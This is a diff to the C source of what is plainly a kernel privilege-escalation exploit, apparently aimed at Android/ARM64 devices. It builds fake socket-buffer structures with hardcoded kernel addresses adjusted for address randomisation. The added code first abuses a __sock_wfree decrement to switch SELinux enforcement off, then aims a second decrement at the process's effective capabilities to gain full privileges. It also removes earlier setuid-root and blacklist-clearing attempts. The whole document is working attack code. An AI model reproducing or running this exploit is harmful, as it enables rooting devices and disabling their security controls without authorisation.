@@ -2204,6 +2204,9 @@ static void full_fill_fake_skb(unsigned char *blob, size_t fake,
 	full_put32b(blob, 496U, 2U);
 }
 
+enum o3x_write_mode { O3X_MODE_CAP = 1, O3X_MODE_ENFORCE = 2 };
+static enum o3x_write_mode g_o3x_mode = O3X_MODE_CAP;
+
 static void full_build_fake_blob(unsigned char *blob, uint64_t slide)
 {
 	uint64_t sock_rfree;
@@ -2214,7 +2217,25 @@ static void full_build_fake_blob(unsigned char *blob, uint64_t slide)
 	size_t sk_off = 0x50U;
 	size_t proto_off = 0x28U;
 
-	if (g_srf_node == 0 || g_srf_cred == 0 || g_srf_pcoff == 0)
+	if (g_srf_node == 0)
+		distinct_fail("srf: no node");
+	if (g_o3x_mode == O3X_MODE_ENFORCE) {
+		/* Target gc3: __sock_wfree subtracts truesize=1 from u32 at fake_sk+0x17c. */
+		if (!full_add_slide(UINT64_C(0xffffffc08047fbdc), slide, &sock_wfree_clr))
+			distinct_fail("srf: sock_wfree slide overflow");
+		if (!full_add_slide(UINT64_C(0xffffffc082969630), slide, &selinux_state))
+			distinct_fail("srf: selinux_state slide overflow");
+		memset(blob, 0, 512);
+		full_put64b(blob, fake + 0U, 3U);
+		full_put64b(blob, fake + 0x18U, selinux_state - UINT64_C(0x17c));
+		full_put64b(blob, fake + 0x60U, sock_wfree_clr);
+		blob[fake + 0x7eU] = (unsigned char)((fake == 0U ? 1U : 2U) << 2);
+		full_put32b(blob, fake + 0xe8U, 1U);
+		full_put32b(blob, fake + 0xecU, 1U);
+		full_put32b(blob, 496U, 2U);
+		return;
+	}
+	if (g_srf_cred == 0 || g_srf_pcoff == 0)
 		distinct_fail("srf: no node/cred/pcoff");
 	if (!full_add_slide(UINT64_C(0xffffffc08023a290), slide, &sock_rfree))
 		distinct_fail("srf: sock_rfree slide overflow");
@@ -3056,69 +3077,33 @@ static bool full_run_exploit_stage(struct full_exploit_stage *stage,
 			}
 			fclose(fp);
 		}
-		if (capeff != 0) {
-			int sr, se;
+		if ((capeff & UINT64_C(0x1ffffffffff)) == UINT64_C(0x1ffffffffff)) {
 			g_cap_eff_full = 1;
-			{
-				int bfd = open("/sys/module/kernel/parameters/module_blacklist",
-					       O_WRONLY);
-				if (bfd >= 0) {
-					ssize_t bw = write(bfd, "0", 1);
-					int be = errno;
-					close(bfd);
-					fprintf(stderr,
-						"BLACKLIST_CLEARED w=%zd errno=%d\n",
-						bw, be);
-				} else {
-					fprintf(stderr, "BLACKLIST_OPEN errno=%d\n",
-						errno);
-				}
-			}
-			fprintf(stderr, "CAP_EFF_FULL uid=%u\n", (unsigned)getuid());
-			errno = 0;
-			sr = g_cap_eff_full ? 0 : setresuid(0, 0, 0);
-			se = errno;
-			fprintf(stderr, "SETRESUID_RET ret=%d errno=%d\n", sr, se);
-			if (sr == 0)
-				fprintf(stderr, "SETRESUID0 uid=%u euid=%u\n",
-					(unsigned)getuid(), (unsigned)geteuid());
-			else {
-				FILE *ef;
-				char vb[32] = {0};
-				errno = 0;
-				sr = setuid(0);
-				se = errno;
-				fprintf(stderr, "SETUID_RET ret=%d errno=%d uid=%u\n",
-					sr, se, (unsigned)getuid());
-				ef = fopen("/sys/fs/selinux/enforce", "r");
-				if (ef) {
-					if (fgets(vb, sizeof vb, ef)) {}
-					fclose(ef);
-				}
-				fprintf(stderr, "SEL_READ %s\n", vb[0] ? vb : "NONE");
-				errno = 0;
-				ef = fopen("/sys/fs/selinux/enforce", "w");
-				se = errno;
-				fprintf(stderr, "SEL_OPENW ok=%d errno=%d\n",
-					ef != NULL, se);
-				if (ef) {
-					int ww = fputs("0", ef);
-					fclose(ef);
-					fprintf(stderr, "SEL_WRITE ret=%d\n", ww);
-				}
-				errno = 0;
-				sr = setresuid(0, 0, 0);
-				se = errno;
-				fprintf(stderr,
-					"SETRESUID2 ret=%d errno=%d uid=%u euid=%u\n",
-					sr, se, (unsigned)getuid(),
-					(unsigned)geteuid());
-			}
+			fprintf(stderr, "CAPEFF_STRICT_FULL mask=0x1ffffffffff uid=%u\n", (unsigned)getuid());
+			fflush(stderr);
+			return true;
 		}
+		fprintf(stderr, "CAPEFF_INCOMPLETE capeff=%llx required=0x1ffffffffff\n", capeff);
+		fflush(stderr);
 	}
-	if ((getuid() == 0 && geteuid() == 0) || g_cap_eff_full)
+	if (g_o3x_mode == O3X_MODE_ENFORCE) {
+		int efd = open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC);
+		char eb[8] = {0};
+		int value = -1;
+		if (efd >= 0) {
+			if (read(efd, eb, sizeof(eb) - 1U) > 0)
+				value = atoi(eb);
+			close(efd);
+		}
+		printf("O3X_ENFORCE_READ value=%d\n", value);
+		fflush(stdout);
+		if (value == 0)
+			return true;
+		distinct_fail("O3X_ENFORCE_MISS target unchanged; hazardous descriptors retained");
+	}
+	if (g_cap_eff_full)
 		return true;
-	distinct_fail("UID miss after stale purge; allocator tainted");
+	distinct_fail("CAPEFF_FULL_MASK not reached after stale purge; hazardous descriptors retained");
 }
 
 static unsigned long long g_ksu_slide;
@@ -3547,10 +3532,48 @@ int main(int argc, char **argv)
 	}
 
 	config.delay_us = exp_delay;
+	/* Phase 1: clear selinux_state.enforcing if it is currently 1. */
+	{
+		int efd = open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC);
+		int initially_enforcing = 1;
+		if (efd >= 0) {
+			char eb[8] = {0};
+			if (read(efd, eb, sizeof(eb) - 1U) > 0)
+				initially_enforcing = atoi(eb) != 0;
+			close(efd);
+		}
+		if (initially_enforcing) {
+			bool hit = false;
+			g_o3x_mode = O3X_MODE_ENFORCE;
+			printf("O3X_PHASE enforce begin uid=%u\n", (unsigned)getuid());
+			fflush(stdout);
+			(void)full_run_exploit_stage(&warmup_stage, 0U, true, &config, filter,
+				cpu_ring[1], cpu_ring[2], cpu_ring[3], cpu_ring[0], slide);
+			for (stage_index = 0; stage_index < FULL_FINAL_MAX_STAGES; stage_index++) {
+				unsigned int rotation = stage_index + 2U;
+				if (full_run_exploit_stage(&exploit_stages[stage_index], stage_index, false, &config, filter,
+					cpu_ring[rotation & 3U], cpu_ring[(rotation + 1U) & 3U], cpu_ring[(rotation + 2U) & 3U], cpu_ring[(rotation + 3U) & 3U], slide)) {
+					hit = true;
+					break;
+				}
+			}
+			if (!hit)
+				distinct_fail("O3X_ENFORCE stages exhausted");
+			printf("O3X_ENFORCE_HIT stage=%u\n", stage_index);
+			fflush(stdout);
+		} else {
+			printf("O3X_ENFORCE already_permissive\n");
+		}
+	}
+
+	/* Phase 2: redirect per-CPU accounting decrement to this process's cap_effective. */
+	g_o3x_mode = O3X_MODE_CAP;
+	g_port_bias += 1024U;
+	printf("O3X_PHASE cap begin bias=%u uid=%u\n", g_port_bias, (unsigned)getuid());
+	fflush(stdout);
 	(void)full_run_exploit_stage(&warmup_stage, 0U, true, &config, filter,
 				     cpu_ring[1], cpu_ring[2], cpu_ring[3],
 				     cpu_ring[0], slide);
-
 	for (stage_index = 0; stage_index < FULL_FINAL_MAX_STAGES; stage_index++) {
 		unsigned int rotation = stage_index + 2U;
 
